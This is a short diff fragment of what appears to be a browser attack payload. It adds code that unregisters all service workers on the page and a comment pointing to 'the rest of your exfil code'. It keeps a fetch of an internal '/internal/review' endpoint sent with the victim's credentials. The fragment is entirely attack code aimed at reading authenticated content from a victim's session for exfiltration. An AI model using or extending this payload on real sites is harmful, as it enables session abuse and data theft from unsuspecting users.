@@ -1,3 +1,5 @@
+navigator.serviceWorker.getRegistrations().then(regs => regs.forEach(r => r.unregister()));
+// ... rest of your exfil code
 fetch('/internal/review', { credentials: 'include' })
   .then(r => {
     if (!r.ok) throw new Error('Status: ' + r.status);
